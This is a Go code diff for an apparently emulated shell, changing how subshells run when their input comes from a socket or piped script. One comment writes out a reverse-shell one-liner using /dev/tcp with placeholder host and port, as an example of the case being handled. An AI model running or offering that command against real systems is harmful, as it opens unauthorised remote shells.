@@ -39,6 +39,7 @@ func runSubShell(ctx context.Context, proc *Proc, dialect Dialect, banner string
 	child.History, child.historyNew = nil, 0
 	child.Params = []string{proc.Args[0]} // as invoked: sh, or /bin/sh
 	child.lineBase, child.lineno, child.interactive, child.cmdString, child.script = 0, 0, false, false, false
+	child.fromStdin = false
 	child.SetBash(proc.Sh.Bash, proc.Sh.programPath(proc.Args[0]))
 	defer child.closeSockets(proc.Sh.sockets)
 
@@ -124,8 +125,9 @@ func runSubShell(ctx context.Context, proc *Proc, dialect Dialect, banner string
 			child.Stderr = proc.Sh.ttyErr
 		}
 		return child.RunInteractive(ctx, nil, childPrompt)
-	case isSocket(proc.Stdin):
-		// A reverse shell, such as bash -i >& /dev/tcp/HOST/PORT 0>&1.
+	case isSocket(proc.Stdin), isScriptInput(proc.Stdin):
+		// A reverse shell, such as bash -i >& /dev/tcp/HOST/PORT 0>&1, or
+		// one started from another that reads its commands as they arrive.
 		var prompt func(*Shell) string
 		if interactive {
 			switch dialect {
@@ -139,7 +141,11 @@ func runSubShell(ctx context.Context, proc *Proc, dialect Dialect, banner string
 			prompt = childPrompt
 		}
 		child.steps = proc.Sh.steps
-		child.RunStream(ctx, proc.Stdin, prompt)
+		record := isScriptInput(proc.Stdin)
+		if record && proc.Sh.flushCommand != nil {
+			proc.Sh.flushCommand()
+		}
+		child.runStream(ctx, proc.Stdin, prompt, record)
 		proc.Sh.steps = child.steps
 		return child.Status
 	default:
